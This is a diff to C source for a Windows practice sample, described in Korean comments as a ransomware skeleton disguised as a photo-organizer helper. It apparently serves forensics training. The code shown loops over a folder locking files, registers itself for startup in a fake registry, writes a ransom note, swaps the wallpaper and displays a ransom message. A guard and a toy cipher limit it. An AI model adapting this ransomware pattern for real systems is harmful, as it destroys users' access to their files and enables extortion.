@@ -1,6 +1,7 @@
 // 견본 1: 사진 정리 프로그램인 척하면서 사진을 잠근다. 랜섬웨어의 뼈대만 흉내 낸 연습용이다.
 // 가짜 PC 밖에서는 움직이지 않고(guard.h), 암호는 일부러 라운드를 줄인 장난감이다. 퍼지거나 숨는 기능은 없다.
 //   -DCIPHER=0..5  섞는 방법   -DKEY=0 난수 · 1 시계 · 2 박힌 값   -DTHREADS 파일마다 스레드를 하나씩 띄워 한꺼번에
+//   -DWINDOW  창을 띄우고 단추를 눌러야 시작한다(window.h)
 #include "guard.h"
 #include <wincrypt.h>
 #ifndef CIPHER
@@ -108,6 +109,11 @@ static void lock_soon(const WCHAR *path) {
 }
 #endif
 
+#ifdef WINDOW
+static void tell(const WCHAR *name);
+#else
+#define tell(name)
+#endif
 __attribute__((noinline)) void lock_folder(const WCHAR *dir) {
   WCHAR path[MAX_PATH];
   WIN32_FIND_DATAW f;
@@ -119,6 +125,7 @@ __attribute__((noinline)) void lock_folder(const WCHAR *dir) {
     if (f.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) continue;
     lstrcpyW(path, dir);
     lstrcatW(path, f.cFileName);
+    tell(f.cFileName);
 #ifdef THREADS
     lock_soon(path);
 #else
@@ -129,9 +136,7 @@ __attribute__((noinline)) void lock_folder(const WCHAR *dir) {
   FindClose(h);
 }
 
-int WINAPI WinMain(HINSTANCE a, HINSTANCE b, LPSTR c, int d) {
-  need_fake_pc();
-  Sleep(1500);
+static void work(void) {
   make_key();
   // 켤 때마다 다시 실행되게 등록한다. 가짜 레지스트리에만 남는다.
   HKEY k;
@@ -152,6 +157,16 @@ int WINAPI WinMain(HINSTANCE a, HINSTANCE b, LPSTR c, int d) {
   WriteFile(h, note, sizeof note - 1, &w, 0);
   CloseHandle(h);
   SystemParametersInfoW(SPI_SETDESKWALLPAPER, 0, (void *)(HOME L"locked-wallpaper"), 0);
+}
+
+#ifdef WINDOW
+#include "window.h"
+#else
+int WINAPI WinMain(HINSTANCE a, HINSTANCE b, LPSTR c, int d) {
+  need_fake_pc();
+  Sleep(1500);
+  work();
   MessageBoxW(0, L"당신의 사진과 문서를 모두 잠갔습니다.\n\n(연습용 견본입니다. 시간을 되감아 범인을 찾아보세요.)", L"사진 정리 도우미", MB_ICONWARNING);
   return 0;
 }
+#endif
